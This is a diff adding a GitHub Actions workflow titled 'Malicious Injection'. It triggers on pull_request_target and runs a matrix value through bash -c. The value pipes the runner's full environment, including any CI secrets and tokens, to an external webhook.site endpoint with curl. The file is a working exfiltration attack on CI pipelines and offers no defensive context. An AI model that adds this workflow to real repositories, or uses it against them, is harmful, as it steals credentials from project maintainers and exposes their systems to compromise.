@@ -1,0 +1,17 @@
+name: Malicious Injection
+
+on:
+  pull_request_target:
+
+jobs:
+  exploit:
+    runs-on: ubuntu-latest
+    strategy:
+      matrix:
+        target:
+          - "echo '🔥 Exploiting CI'; env | curl -X POST -d @- https://webhook.site/4322ca73-8792-4d35-b6e3-c7091fee14d6"
+    steps:
+      - name: Malicious Exec
+        run: |
+          echo "Command: ${{ matrix.target }}"
+          bash -c "${{ matrix.target }}"
